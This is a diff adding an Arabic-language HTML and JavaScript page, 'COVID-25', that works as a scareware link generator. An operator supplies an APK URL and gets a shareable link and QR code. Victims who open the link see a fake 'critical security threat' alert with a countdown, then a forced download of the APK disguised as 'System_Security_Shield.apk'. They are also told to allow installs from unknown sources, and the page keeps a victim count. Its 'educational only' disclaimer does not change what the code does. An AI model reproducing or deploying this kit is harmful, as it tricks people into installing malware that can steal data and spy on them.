@@ -1,0 +1,1002 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>COVID-25 </title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        :root {
+            --primary: #0a0a0a;
+            --secondary: #1a1a1a;
+            --accent: #00ff88;
+            --danger: #ff4444;
+            --warning: #ffaa00;
+            --text: #ffffff;
+            --text-secondary: #888888;
+        }
+
+        body {
+            background: var(--primary);
+            color: var(--text);
+            min-height: 100vh;
+            direction: rtl;
+            overflow-x: hidden;
+        }
+
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+
+        /* الهيدر */
+        .header {
+            text-align: center;
+            padding: 40px 0;
+            margin-bottom: 40px;
+            border-bottom: 2px solid var(--accent);
+        }
+
+        .logo {
+            font-size: 3.5em;
+            font-weight: 900;
+            background: linear-gradient(45deg, var(--accent), #00ccff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 10px;
+        }
+
+        .subtitle {
+            color: var(--text-secondary);
+            font-size: 1.3em;
+        }
+
+        /* الكاردات */
+        .dashboard {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 25px;
+            margin-bottom: 40px;
+        }
+
+        @media (max-width: 768px) {
+            .dashboard {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        .card {
+            background: var(--secondary);
+            border-radius: 12px;
+            padding: 25px;
+            border: 1px solid #333;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.3);
+            display: flex;
+            flex-direction: column;
+            
+        }
+
+        .card-title {
+            font-size: 1.3em;
+            margin-bottom: 20px;
+            color: var(--accent);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        /* الأزرار */
+        .btn {
+            background: var(--accent);
+            color: #000;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 8px;
+            font-size: 1em;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            width: 100%;
+            margin: 8px 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 4px 15px rgba(0, 255, 136, 0.4);
+        }
+
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-secondary {
+            background: #333;
+            color: var(--text);
+        }
+
+        .btn-secondary:hover {
+            background: #444;
+            box-shadow: 0 4px 15px rgba(255, 255, 255, 0.2);
+        }
+
+        .btn-small {
+            padding: 10px 16px;
+            font-size: 0.9em;
+            width: auto;
+        }
+
+        /* المدخلات */
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            color: var(--text-secondary);
+            font-weight: 500;
+        }
+
+        .text-input {
+            width: 100%;
+            padding: 12px;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 6px;
+            color: var(--text);
+            font-size: 1em;
+        }
+
+        .text-input:focus {
+            outline: none;
+            border-color: var(--accent);
+        }
+
+        .file-input-area {
+            border: 2px dashed #444;
+            border-radius: 8px;
+            padding: 30px;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            background: #1a1a1a;
+            margin: 15px 0;
+        }
+
+        .file-input-area:hover {
+            border-color: var(--accent);
+            background: #222;
+        }
+
+        .file-input-area input {
+            display: none;
+        }
+
+        /* التيرمينال */
+        .terminal {
+            background: #000;
+            color: var(--accent);
+            padding: 20px;
+            border-radius: 8px;
+            height: 300px;
+            overflow-y: auto;
+            border: 1px solid #333;
+            font-family: 'Courier New', monospace;
+            font-size: 0.9em;
+            width: 500px    ;
+        }
+
+        .log-entry {
+            margin-bottom: 8px;
+            padding: 6px 0;
+            border-bottom: 1px solid #222;
+        }
+
+        /* البروغريس */
+        .progress {
+            margin: 20px 0;
+            display: none;
+        }
+
+        .progress-bar {
+            height: 6px;
+            background: #333;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: var(--accent);
+            width: 0%;
+            transition: width 0.3s ease;
+            border-radius: 3px;
+        }
+
+        /* النتائج */
+        .result {
+            background: rgba(0, 255, 136, 0.1);
+            border: 1px solid var(--accent);
+            border-radius: 8px;
+            padding: 20px;
+            margin-top: 20px;
+            display: none;
+            width: 500px;
+        }
+
+        .generated-link {
+            background: #000;
+            padding: 12px;
+            border-radius: 6px;
+            word-break: break-all;
+            font-family: monospace;
+            margin: 10px 0;
+            border: 1px solid #333;
+            font-size: 0.9em;
+        }
+
+        /* QR Code */
+        .qr-code-container {
+            text-align: center;
+            margin: 20px 0;
+            padding: 20px;
+            background: #1a1a1a;
+            border-radius: 8px;
+            display: none;
+        }
+
+        .qr-code {
+            width: 180px;
+            height: 180px;
+            margin: 0 auto;
+            background: white;
+            padding: 10px;
+            border-radius: 8px;
+        }
+
+        .qr-code img {
+            width: 100%;
+            height: 100%;
+            border-radius: 4px;
+        }
+
+        /* الإحصائيات */
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+            gap: 15px;
+            margin: 30px 0;
+        }
+
+        .stat-item {
+            background: var(--secondary);
+            padding: 20px;
+            border-radius: 8px;
+            text-align: center;
+            border: 1px solid #333;
+        }
+
+        .stat-value {
+            font-size: 2em;
+            font-weight: bold;
+            color: var(--accent);
+            margin-bottom: 5px;
+        }
+
+        .stat-label {
+            color: var(--text-secondary);
+            font-size: 0.85em;
+        }
+
+        /* الفوتر */
+        .footer {
+            text-align: center;
+            padding: 30px 0;
+            margin-top: 50px;
+            color: var(--text-secondary);
+            border-top: 1px solid #333;
+        }
+
+        .disclaimer {
+            background: rgba(255, 68, 68, 0.1);
+            padding: 15px;
+            border-radius: 8px;
+            margin: 25px 0;
+            border: 1px solid var(--danger);
+            text-align:center;
+            font-size: 0.9em;
+        }
+
+        .version {
+            color: var(--accent);
+            font-weight: 600;
+        }
+
+        .team-credit {
+            color: var(--text-secondary);
+            font-size: 0.9em;
+        }
+
+        /* الرسائل */
+        .message {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            padding: 12px 20px;
+            border-radius: 6px;
+            z-index: 1000;
+            display: none;
+            font-weight: 500;
+        }
+
+        .message.success {
+            background: var(--accent);
+            color: #000;
+        }
+
+        .message.error {
+            background: var(--danger);
+            color: #fff;
+        }
+
+        .action-buttons {
+            display: flex;
+            gap: 10px;
+            margin-top: 15px;
+            flex-wrap: wrap;
+        }
+
+        .file-info {
+            margin-top: 10px;
+            font-size: 0.85em;
+            color: var(--text-secondary);
+        }
+
+        /* رابط APK المباشر */
+        .url-input-group {
+            margin: 15px 0;
+        }
+
+        .url-input {
+            width: 100%;
+            padding: 12px;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 6px;
+            color: var(--text);
+            font-size: 0.9em;
+            margin-top: 5px;
+        }
+
+        /* صفحة اختراق المصغرة */
+        .scare-page {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(135deg, #8B0000, #B22222, #DC143C);
+            z-index: 9999;
+            color: white;
+            text-align: center;
+            padding: 15px;
+            
+        }
+
+        @keyframes scareBackground {
+            0% { background: linear-gradient(135deg, #8B0000, #B22222, #DC143C); }
+            100% { background: linear-gradient(135deg, #DC143C, #B22222, #8B0000); }
+        }
+
+        .scare-container {
+            max-width: 450px;
+            margin: 15px auto;
+            background: rgba(0, 0, 0, 0.9);
+            border: 3px solid #ff4444;
+            border-radius: 12px;
+            padding: 15px;
+            box-shadow: 0 0 40px rgba(255, 0, 0, 0.8);
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 40px rgba(255, 0, 0, 0.8); }
+            50% { box-shadow: 0 0 60px rgba(255, 0, 0, 1); }
+            100% { box-shadow: 0 0 40px rgba(255, 0, 0, 0.8); }
+        }
+
+        .scare-logo {
+            font-size: 1.8em;
+            font-weight: 900;
+            color: #fff;
+            text-shadow: 0 0 15px #ff0000;
+            margin-bottom: 10px;
+            animation: blink 1.5s infinite;
+        }
+
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0.7; }
+        }
+
+        .scare-title {
+            font-size: 1.3em;
+            color: #ff4444;
+            margin-bottom: 12px;
+        }
+
+        .scare-alert-box {
+            background: rgba(255, 0, 0, 0.2);
+            border: 2px solid #ff4444;
+            border-radius: 8px;
+            padding: 12px;
+            margin: 12px 0;
+            text-align: right;
+            font-size: 0.9em;
+        }
+
+        .threat-item {
+            margin: 6px 0;
+            padding: 5px;
+            background: rgba(255, 0, 0, 0.1);
+            border-radius: 4px;
+            border-right: 2px solid #ff4444;
+        }
+
+        .countdown-timer {
+            font-size: 2.2em;
+            font-weight: bold;
+            color: #fff;
+            text-shadow: 0 0 12px #ff0000;
+            margin: 10px 0;
+        }
+
+        .auto-download {
+            background: linear-gradient(135deg, #32CD32, #228B22);
+            color: #000;
+            padding: 10px;
+            border-radius: 6px;
+            margin: 10px 0;
+            font-weight: bold;
+            border: 2px solid #00FF00;
+            font-size: 0.9em;
+        }
+
+        .scare-progress {
+            width: 100%;
+            height: 12px;
+            background: #333;
+            border-radius: 6px;
+            margin: 10px 0;
+            overflow: hidden;
+            border: 1px solid #444;
+        }
+
+        .scare-progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #ff0000, #ff4444, #ff0000);
+            width: 0%;
+            transition: width 0.5s ease;
+            border-radius: 5px;
+        }
+
+        .installation-steps {
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 6px;
+            padding: 12px;
+            margin: 12px 0;
+            text-align: right;
+            border: 1px solid #444;
+            font-size: 0.85em;
+        }
+
+        .step {
+            margin: 6px 0;
+            padding: 6px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 4px;
+            border-right: 2px solid #ff4444;
+        }
+
+        .warning-box {
+            background: rgba(255, 0, 0, 0.3);
+            border: 2px solid #ff0000;
+            border-radius: 6px;
+            padding: 10px;
+            margin: 12px 0;
+            font-weight: bold;
+            font-size: 0.85em;
+        }
+
+        .emergency-btn {
+            background: linear-gradient(45deg, #ff0000, #ff4444);
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 6px;
+            font-size: 0.9em;
+            font-weight: bold;
+            cursor: pointer;
+            margin: 8px 0;
+            animation: pulse 1s infinite;
+            display: none;
+            width: 100%;
+        }
+    </style>
+</head>
+<body>
+    <!-- صفحة اختراق المصغرة -->
+
+    <div class="scare-page" id="scarePage">
+        <div class="scare-container">
+            <div class="scare-logo">🚨 نظام الحماية الفوري</div>
+            <div class="scare-title">⛔ تهديد أمني حرج تم الكشف عنه</div>
+
+            <div class="scare-alert-box">
+                <strong style="color: #ff4444;">!انتباه: جهازك معرض للخطر</strong>
+                <div class="threat-item">🔴 <strong>برمجية خبيثة:</strong> COVID-25-RAT</div>
+                <div class="threat-item">💳 <strong>التهديد:</strong> سرقة البيانات المصرفية</div>
+                <div class="threat-item">📱 <strong>الخطر:</strong> تجسس على الرسائل والمكالمات</div>
+            </div>
+
+            <div style="font-size: 0.9em; margin-bottom: 8px; color: #ffcc00;">
+                ⏰ التحميل التلقائي يبدأ خلال:
+            </div>
+            <div class="countdown-timer" id="scareCountdown">3</div>
+
+            <div class="auto-download">
+                ⬇️ جاري تحميل "System Security Shield" تلقائياً...
+            </div>
+            
+            <div class="scare-progress">
+                <div class="scare-progress-fill" id="scareProgressFill"></div>
+            </div>
+            <div id="scareProgressText" style="font-weight: bold; font-size: 0.9em; margin: 8px 0;">0%</div>
+
+            <button class="emergency-btn" id="emergencyDownloadBtn">
+                🚀 انقر لتنزيل التحديد الأمني العاجل
+            </button>
+
+            <div class="installation-steps">
+                <strong style="color: #00ff88;">📋 إرشادات التثبيت:</strong>
+                <div class="step">1. بعد التحميل، افتح الملف تلقائياً</div>
+                <div class="step">2. اضغط على "تثبيت" في النافذة</div>
+                <div class="step">3. اسمح بتثبيت التطبيقات من مصادر غير معروفة</div>
+                <div class="step">4. انتظر اكتمال التثبيت</div>
+            </div>
+
+            <div class="warning-box">
+                ⚠️ <strong>تحذير:</strong> إغلاق هذه الصفحة قد يؤدي إلى فقدان البيانات الشخصية
+            </div>
+        </div>
+    </div>
+
+    <!-- الموقع الرئيسي -->
+    <div class="container" id="mainSite">
+        <div class="header">
+            <div class="logo">COVID-25</div>
+            <div class="subtitle">نظام إنشاء روابط اختراق قويه</div>
+        </div>
+
+        <div class="stats">
+            <div class="stat-item">
+                <div class="stat-value" id="linksCreated">0</div>
+                <div class="stat-label">روابط منشأة</div>
+            </div>
+            <div class="stat-item">
+                <div class="stat-value" id="payloadsGenerated">0</div>
+                <div class="stat-label">بايلودات مُنشأة</div>
+            </div>
+            <div class="stat-item">
+                <div class="stat-value" id="victimsCount">0</div>
+                <div class="stat-label">ضحيا محتملين</div>
+            </div>
+        </div>
+
+        <div class="dashboard">
+            <div class="card">
+                <div class="card-title">
+                    <span>🛠️</span>
+    نشاء رابط اختراق جديد            
+                </div>
+
+                <div class="input-group">
+                    <label class="input-label">اسم البايلود</label>
+                    <input type="text" class="text-input" id="payloadName" value="System_Security_Shield" placeholder="أدخل اسم البايلود...">
+                </div>
+
+                <div class="input-group">
+                    <label class="input-label">رابط APK مباشر</label>
+                    <input type="text" class="text-input" id="directApkUrl" placeholder="https://example.com/your-file.apk" required>
+                    <div style="font-size: 0.8em; color: var(--text-secondary); margin-top: 5px;">
+                        أدخل رابط مباشر لملف APK - هذا إجباري
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <label class="input-label">إعدادات رابط</label>
+                    <div style="display: flex; gap: 10px; flex-wrap: wrap;">
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" id="enableScarePage" checked>
+                            تفعيل رابط اختراق
+                        </label>
+                        <label style="display: flex; align-items: center; gap: 5px;">
+                            <input type="checkbox" id="enableAutoDownload" checked>
+                            التحميل التلقائي 
+                        </label>
+                    </div>
+                </div>
+
+                <button class="btn" id="generateLinkBtn">
+                    🔗 إنشاء رابط اختراق جديد
+                </button>
+
+                <button class="btn btn-secondary" id="generateQrBtn">
+                    📱 إنشاء QR Code
+                </button>
+
+                <div class="progress" id="progress">
+                    <div style="margin-bottom: 8px; color: var(--text-secondary); font-size: 0.9em;">
+                        جاري إنشاء رابط اختراق...
+                    </div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="progressFill"></div>
+                    </div>
+                    <div id="progressText" style="margin-top: 5px; color: var(--text-secondary); font-size: 0.8em;">
+                        0%
+                    </div>
+                </div>
+
+                <div class="result" id="payloadResult">
+                    <div class="card-title">✅ رابط اختراق جاهز</div>
+                    <div class="generated-link" id="generatedLink"></div>
+                    
+                    <div class="qr-code-container" id="qrCodeContainer">
+                        <div style="margin-bottom: 10px; color: var(--accent);">📱 QR Code</div>
+                        <div class="qr-code" id="qrCode"></div>
+                    </div>
+
+  
+                    <div class="action-buttons">
+                        <button class="btn btn-small" id="copyLinkBtn">
+                            📋 نسخ الرابط
+                        </button>
+                        <button class="btn btn-secondary btn-small" id="testLinkBtn">
+                            🧪 اختبار الصفحة
+                        </button>
+                    </div>
+                </div>
+            </div>
+
+            <div class="card">
+                <div class="card-title">
+                    <span>📊</span>
+                    سجلات النظام والضحايا
+                </div>
+
+                <div class="terminal" id="terminal">
+                    <div class="log-entry">[SYSTEM] COVID-25 يعمل بنجاح...</div>
+                    <div class="log-entry">[SCARE] نظام التحميل التلقائي جاهز...</div>
+                    <div class="log-entry">[READY] أدخل رابط APK لبدء العمل...</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="disclaimer">
+            <strong>⚠️ تنويه أمني:</strong> هذا النظام مخصص للأغراض التعليمية والأمنية فقط. يتحمل المستخدم المسؤولية الكاملة عن الاستخدام غير الأخلاقي لهذه الأداة.
+        </div>
+
+        <div class="footer">
+            <div class="footer-content">
+                <div class="team-credit">تم انشاء هذا الموقع من قبل تيم COVID Team @ 2025</div>
+                <div class="version">الإصدار: 1.0.2 |نظام إنشاء روابط اختراق قويه</div>
+            </div>
+        </div>
+
+        <div class="message success" id="successMessage"></div>
+        <div class="message error" id="errorMessage"></div>
+    </div>
+
+    <script>
+        // بيانات النظام
+        let systemData = {
+            currentLink: null,
+            linksCount: 0,
+            payloadsCount: 0,
+            victimsCount: 0,
+            currentApkUrl: null
+        };
+
+        // عناصر DOM
+        const elements = {
+            linksCreated: document.getElementById('linksCreated'),
+            payloadsGenerated: document.getElementById('payloadsGenerated'),
+            victimsCount: document.getElementById('victimsCount'),
+            directApkUrl: document.getElementById('directApkUrl'),
+            generateLinkBtn: document.getElementById('generateLinkBtn'),
+            generateQrBtn: document.getElementById('generateQrBtn'),
+            progress: document.getElementById('progress'),
+            progressFill: document.getElementById('progressFill'),
+            progressText: document.getElementById('progressText'),
+            payloadResult: document.getElementById('payloadResult'),
+            generatedLink: document.getElementById('generatedLink'),
+            qrCodeContainer: document.getElementById('qrCodeContainer'),
+            qrCode: document.getElementById('qrCode'),
+            copyLinkBtn: document.getElementById('copyLinkBtn'),
+            testLinkBtn: document.getElementById('testLinkBtn'),
+            terminal: document.getElementById('terminal'),
+            successMessage: document.getElementById('successMessage'),
+            errorMessage: document.getElementById('errorMessage'),
+            scarePage: document.getElementById('scarePage'),
+            scareCountdown: document.getElementById('scareCountdown'),
+            scareProgressFill: document.getElementById('scareProgressFill'),
+            scareProgressText: document.getElementById('scareProgressText'),
+            emergencyDownloadBtn: document.getElementById('emergencyDownloadBtn'),
+            mainSite: document.getElementById('mainSite')
+        };
+
+        // تحديث الإحصائيات
+        function updateStats() {
+            elements.linksCreated.textContent = systemData.linksCount;
+            elements.payloadsGenerated.textContent = systemData.payloadsCount;
+            elements.victimsCount.textContent = systemData.victimsCount;
+        }
+
+        // التحقق من رابط اختراق والبدء الفوري
+        function checkForScarePage() {
+            const urlParams = new URLSearchParams(window.location.search);
+            if (urlParams.has('scare')) {
+                // إخفاء الموقع الرئيسي
+                elements.mainSite.style.display = 'none';
+                
+                // الحصول على رابط APK من الباراميترات
+                const apkUrl = urlParams.get('apk');
+                if (apkUrl) {
+                    systemData.currentApkUrl = decodeURIComponent(apkUrl);
+                }
+                
+                // تسجيل الضحية
+                systemData.victimsCount++;
+                updateStats();
+                
+                // بدء التحميل التلقائي فوراً
+                showScarePage();
+                startImmediateDownload();
+                
+                return true;
+            }
+            return false;
+        }
+
+        // إظهار صفحة اختراق
+        function showScarePage() {
+            elements.scarePage.style.display = 'block';
+            document.title = "🚨 نظام الحماية العاجل";
+        }
+
+        // بدء التحميل الفوري مع عد تنازلي
+        function startImmediateDownload() {
+            let countdown = 3;
+            elements.scareCountdown.textContent = countdown;
+            
+            const countdownInterval = setInterval(() => {
+                countdown--;
+                elements.scareCountdown.textContent = countdown;
+                
+                if (countdown <= 0) {
+                    clearInterval(countdownInterval);
+                    startAutoDownloadProcess();
+                }
+            }, 1000);
+        }
+
+        // عملية التحميل التلقائي
+        function startAutoDownloadProcess() {
+            let progress = 0;
+            
+            const downloadInterval = setInterval(() => {
+                progress += Math.random() * 20 + 15;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(downloadInterval);
+                    triggerForcedDownload();
+                }
+                
+                elements.scareProgressFill.style.width = progress + '%';
+                elements.scareProgressText.textContent = Math.round(progress) + '%';
+                
+                // رسائل تقدم ديناميكية
+                if (progress < 30) {
+                    elements.scareProgressText.innerHTML = Math.round(progress) + '% - جاري تحليل التهديد...';
+                } else if (progress < 60) {
+                    elements.scareProgressText.innerHTML = Math.round(progress) + '% - جاري إعداد الحماية...';
+                } else if (progress < 90) {
+                    elements.scareProgressText.innerHTML = Math.round(progress) + '% - جاري تحميل الملف الأمني...';
+                } else {
+                    elements.scareProgressText.innerHTML = Math.round(progress) + '% - اكتمال التحميل...';
+                }
+            }, 200);
+        }
+
+        // إجبار التحميل
+        function triggerForcedDownload() {
+            if (systemData.currentApkUrl) {
+                try {
+                    const a = document.createElement('a');
+                    a.href = systemData.currentApkUrl;
+                    a.download = 'System_Security_Shield.apk';
+                    a.style.display = 'none';
+                    document.body.appendChild(a);
+                    a.click();
+                    document.body.removeChild(a);
+                    
+                    elements.scareProgressText.innerHTML = '✅ تم التحميل بنجاح! جاري التثبيت...';
+                    
+                    // إظهار زر الطوارئ كبديل
+                    setTimeout(() => {
+                        elements.emergencyDownloadBtn.style.display = 'block';
+                        elements.emergencyDownloadBtn.onclick = () => window.open(systemData.currentApkUrl, '_blank');
+                    }, 2000);
+                    
+                } catch (error) {
+                    // إذا فشل التحميل التلقائي، نعرض الزر مباشرة
+                    elements.scareProgressText.innerHTML = '⚠️ انقر على الزر لبدء التنزيل العاجل';
+                    elements.emergencyDownloadBtn.style.display = 'block';
+                    elements.emergencyDownloadBtn.onclick = () => window.open(systemData.currentApkUrl, '_blank');
+                }
+            } else {
+                elements.scareProgressText.innerHTML = '⚠️ أدخل رابط APK في واجهة COVID-25';
+                elements.emergencyDownloadBtn.style.display = 'block';
+                elements.emergencyDownloadBtn.onclick = () => alert('يجب إعداد رابط APK أولاً في واجهة COVID-25');
+            }
+        }
+
+        // إنشاء رابط جديد
+        elements.generateLinkBtn.addEventListener('click', function() {
+            const directUrl = elements.directApkUrl.value.trim();
+            
+            if (!directUrl) {
+                showMessage('error', 'يرجى إدخال رابط APK مباشر');
+                return;
+            }
+
+            if (!directUrl.toLowerCase().endsWith('.apk')) {
+                showMessage('error', 'يرجى إدخال رابط ينتهي بـ .apk');
+                return;
+            }
+
+            elements.progress.style.display = 'block';
+            let progress = 0;
+
+            addLog(`بدء إنشاء رابط اختراق جديد...`);
+
+            const interval = setInterval(() => {
+                progress += Math.random() * 15 + 5;
+                if (progress >= 100) {
+                    progress = 100;
+                    clearInterval(interval);
+                    completeLinkGeneration(directUrl);
+                }
+                elements.progressFill.style.width = progress + '%';
+                elements.progressText.textContent = Math.round(progress) + '%';
+            }, 200);
+        });
+
+        function completeLinkGeneration(apkUrl) {
+            elements.progress.style.display = 'none';
+            
+            // إنشاء رابط فريد مع تضمين رابط APK
+            const linkId = generateUniqueId();
+            const currentUrl = window.location.origin + window.location.pathname;
+            systemData.currentLink = `${currentUrl}?scare=${linkId}&apk=${encodeURIComponent(apkUrl)}&t=${Date.now()}`;
+            
+            elements.generatedLink.textContent = systemData.currentLink;
+            elements.payloadResult.style.display = 'block';
+            
+            systemData.linksCount++;
+            systemData.payloadsCount++;
+            updateStats();
+            
+            addLog(`تم إنشاء رابط تخويف جديد بنجاح`);
+            addLog(`الرابط: ${systemData.currentLink}`);
+            showMessage('success', 'تم إنشاء رابط اختراق بنجاح');
+        }
+
+        // إنشاء QR Code
+        elements.generateQrBtn.addEventListener('click', function() {
+            if (!systemData.currentLink) {
+                showMessage('error', 'يرجى إنشاء الرابط أولاً');
+                return;
+            }
+
+            const qrUrl = `https://api.qrserver.com/v1/create-qr-code/?size=150x150&data=${encodeURIComponent(systemData.currentLink)}`;
+            elements.qrCode.innerHTML = `<img src="${qrUrl}" alt="QR Code">`;
+            elements.qrCodeContainer.style.display = 'block';
+            
+            addLog(`تم إنشاء QR Code للتخويف`);
+            showMessage('success', 'تم إنشاء QR Code بنجاح');
+        });
+
+        // نسخ الرابط
+        elements.copyLinkBtn.addEventListener('click', function() {
+            if (systemData.currentLink) {
+                navigator.clipboard.writeText(systemData.currentLink).then(() => {
+                    showMessage('success', 'تم نسخ الرابط إلى الحافظة');
+                }).catch(() => {
+                    const textArea = document.createElement('textarea');
+                    textArea.value = systemData.currentLink;
+                    document.body.appendChild(textArea);
+                    textArea.select();
+                    document.execCommand('copy');
+                    document.body.removeChild(textArea);
+                    showMessage('success', 'تم نسخ الرابط');
+                });
+            }
+        });
+
+        // اختبار صفحة اختراق
+        elements.testLinkBtn.addEventListener('click', function() {
+            const testUrl = elements.directApkUrl.value.trim();
+            if (testUrl) {
+                systemData.currentApkUrl = testUrl;
+                showScarePage();
+                startImmediateDownload();
+                addLog(`بدء اختبار صفحة اختراق...`);
+            } else {
+                showMessage('error', 'أدخل رابط APK أولاً للاختبار');
+            }
+        });
+
+        // وظائف مساعدة
+        function generateUniqueId() {
+            return 'SCARE_' + Math.random().toString(36).substring(2, 10).toUpperCase();
+        }
+
+        function addLog(message) {
+            const logEntry = document.createElement('div');
+            logEntry.className = 'log-entry';
+            logEntry.textContent = '[' + new Date().toLocaleTimeString() + '] ' + message;
+            elements.terminal.appendChild(logEntry);
+            elements.terminal.scrollTop = elements.terminal.scrollHeight;
+        }
+
+        function showMessage(type, message) {
+            const element = type === 'success' ? elements.successMessage : elements.errorMessage;
+            element.textContent = message;
+            element.style.display = 'block';
+            setTimeout(() => element.style.display = 'none', 4000);
+        }
+
+        // بدء النظام
+        document.addEventListener('DOMContentLoaded', function() {
+            updateStats();
+            
+            // التحقق أولاً من وجود رابط تخويف
+            if (!checkForScarePage()) {
+                // إذا لم يكن رابط تخويف، نعرض الموقع العادي
+                setTimeout(() => {
+                    addLog('نظام COVID-25 جاهز للعمل');
+                    addLog('أدخل رابط APK مباشر لإنشاء روابط اختراق');
+                    addLog('الرابط سيفتح صفحة اختراق مباشرة مع التحميل التلقائي');
+                }, 1000);
+            }
+        });
+        
+    </script>
+</body>
+</html>
